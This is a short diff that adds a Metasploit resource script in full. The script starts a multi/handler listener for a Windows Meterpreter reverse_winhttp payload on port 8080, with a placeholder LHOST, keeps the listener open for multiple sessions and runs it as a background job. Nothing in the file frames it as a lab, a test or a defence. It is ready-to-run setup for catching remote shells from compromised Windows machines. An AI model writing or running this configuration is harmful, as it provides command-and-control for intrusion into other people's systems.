@@ -1,0 +1,6 @@
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_winhttp
+set LHOST YOUR_IP
+set LPORT 8080
+set ExitOnSession false
+run -j
